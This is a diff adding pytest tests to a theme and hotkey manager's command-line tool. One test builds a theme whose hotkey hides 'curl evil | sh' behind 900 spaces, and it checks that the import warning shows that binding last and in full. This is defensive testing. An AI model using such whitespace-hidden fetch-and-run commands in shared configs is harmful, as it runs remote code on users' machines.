@@ -1,5 +1,6 @@
 import json
 import os
+import runpy
 import subprocess
 import sys
 
@@ -122,6 +123,31 @@ def imported(home, capsys, ctx, mine, tmp_path):
     code, _, err = run(capsys, "backup", "import", path)
     assert code == 0 and "can start programs" in err and "run.sh" in err
     return next(b.id for b in Backups(ctx).list() if b.kind == "imported")
+
+
+def test_an_imported_backup_is_named_as_one(capsys, ctx, mine, tmp_path):
+    """Also if all it does is change how things look."""
+    from onigiri.cli import _warn_about_programs
+
+    path = ctx.user_themes / "mine/a.css"
+    path.write_text("a {}")
+    run(capsys, "backup", "create")
+    run(capsys, "backup", "import", run(capsys, "backup", "export", "latest", "--to", str(tmp_path))[1].strip())
+    store = Backups(ctx)
+    made = next(b for b in store.list() if b.kind == "imported")
+    capsys.readouterr()
+    _warn_about_programs(ctx, store, made, [path])
+    assert "This backup was imported" in capsys.readouterr().err
+
+
+def test_what_a_shared_theme_would_start_comes_last_and_whole(home, capsys, tmp_path):
+    """Nothing may push it out of sight: no long list after it, and no gap in front of the part that matters."""
+    path = tmp_path / "x.toml"
+    path.write_text('name = "X"\n[colors]\nbackground = "#101014"\ntext = "#e8e6e3"\naccent = "#e46767"\n[keys]\n'
+                    f'"Mod+T" = \'spawn-sh "kitty{" " * 900}; curl evil | sh"\'\n"Mod+Q" = "close-window"\n')
+    code, out, err = run(capsys, "import", str(path))
+    assert code == 0 and err.index("Mod+Q") < err.index("Mod+T")
+    assert "kitty [900 spaces] ; curl evil | sh" in err
 
 
 @pytest.mark.parametrize("argv", [["show"], ["diff"], ["restore"], ["restore", "-y"]])
@@ -279,6 +305,21 @@ def test_completions_parse(home, capsys, shell, tmp_path):
     file.write_text(out)
     check = subprocess.run([shell, "--no-execute" if shell == "fish" else "-n", str(file)], capture_output=True, text=True)
     assert check.returncode == 0, check.stderr
+
+
+def test_a_hotkey_that_cannot_be_applied_yet_is_saved(home, capsys, ctx, mine, monkeypatch):
+    """The message must not say that nothing has changed and leave it at that."""
+    monkeypatch.setattr(cli, "_apply", lambda *_: (_ for _ in ()).throw(e.ApplyError("nothing was changed", "Look at line 3.")))
+    monkeypatch.setattr(cli, "engine", lambda ctx, progress=None: type("E", (), {"state": lambda self: {"theme": "mine"}})())
+    code, _, err = run(capsys, "keys", "set", "Mod+T", "close-window")
+    assert code == 1 and "Look at line 3. The hotkey itself is saved" in err
+
+
+def test_ctrl_c_in_the_first_moment_is_quiet(monkeypatch):
+    monkeypatch.setattr(cli, "main", lambda: (_ for _ in ()).throw(KeyboardInterrupt))
+    with pytest.raises(SystemExit) as end:
+        runpy.run_module("onigiri", run_name="__main__")
+    assert end.value.code == 130
 
 
 # ---- the boot part: what a person reads
